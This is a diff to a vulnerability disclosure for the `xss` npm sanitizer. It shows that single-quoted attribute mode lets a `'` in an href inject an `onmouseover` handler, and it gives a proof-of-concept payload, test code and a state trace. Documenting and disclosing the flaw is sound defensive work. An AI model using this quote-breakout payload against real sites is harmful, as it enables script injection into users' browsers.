@@ -1,6 +1,6 @@
 # `xss` lets a single quote break out of an attribute in single-quoted mode
 
-With the documented `singleQuotedAttributeValue: true` option, `xss@1.0.17` wraps allowed attribute values in single quotes but escapes only double quotes. An attacker-controlled `href` containing `'` ends the attribute and adds an event handler, so the sanitized HTML executes script in the browser.
+With the documented `singleQuotedAttributeValue: true` option, `xss@1.0.17` wraps allowed attribute values in single quotes but escapes only double quotes. An attacker-controlled `href` containing `'` ends the attribute and adds an event handler, so the sanitized HTML carries an event handler that runs when the user hovers the link. This was reported upstream on 2024-09-30 as https://github.com/leizongmin/js-xss/issues/291, with fix PR https://github.com/leizongmin/js-xss/pull/290. Both are still open, and 1.0.17 is still affected.
 
 ## The bug
 
@@ -27,9 +27,11 @@ Measured with `xss@1.0.17` on Node v26.13.1. The default double-quoted output ke
 
 ## The model
 
-The sanitizer emits an attribute value containing `'` inside single quotes. The invariant: the sanitized anchor still has one attribute and no event handler.
+The model imports `lib/index.js` from `xss@1.0.17` and sanitizes one anchor with `singleQuotedAttributeValue: true`. The sanitizer emits an attribute value containing `'` inside single quotes. The invariant: the sanitized anchor still has one attribute and no event handler.
 
 ```ts
+import filterXSS from "./package/lib/index.js";
+
 let tested = false;
 let sanitized = "";
 let parsedAttributes = 0;
@@ -37,9 +39,13 @@ let handlerPresent = false;
 
 export function sanitize(): void {
   if (tested) return;
-  sanitized = "<a href='http://x/' onmouseover='alert(1)'>x</a>";
-  parsedAttributes = 2;
-  handlerPresent = true;
+  sanitized = filterXSS("<a href=\"http://x/' onmouseover='alert(1)\">x</a>", {
+    singleQuotedAttributeValue: true,
+  });
+  const tag = sanitized.slice(0, sanitized.indexOf(">"));
+  const attributes = tag.match(/ [a-z]+='[^']*'/g) ?? [];
+  parsedAttributes = attributes.length;
+  handlerPresent = attributes.some((attribute) => attribute.startsWith(" on"));
   tested = true;
 }
 
@@ -59,7 +65,7 @@ State 1: <Initial predicate>
 /\ parsedAttributes = 0
 /\ handlerPresent = FALSE
 
-State 2: <sanitize()>
+State 2: <sanitize>
 /\ tested = TRUE
 /\ sanitized = "<a href='http://x/' onmouseover='alert(1)'>x</a>"
 /\ parsedAttributes = 2
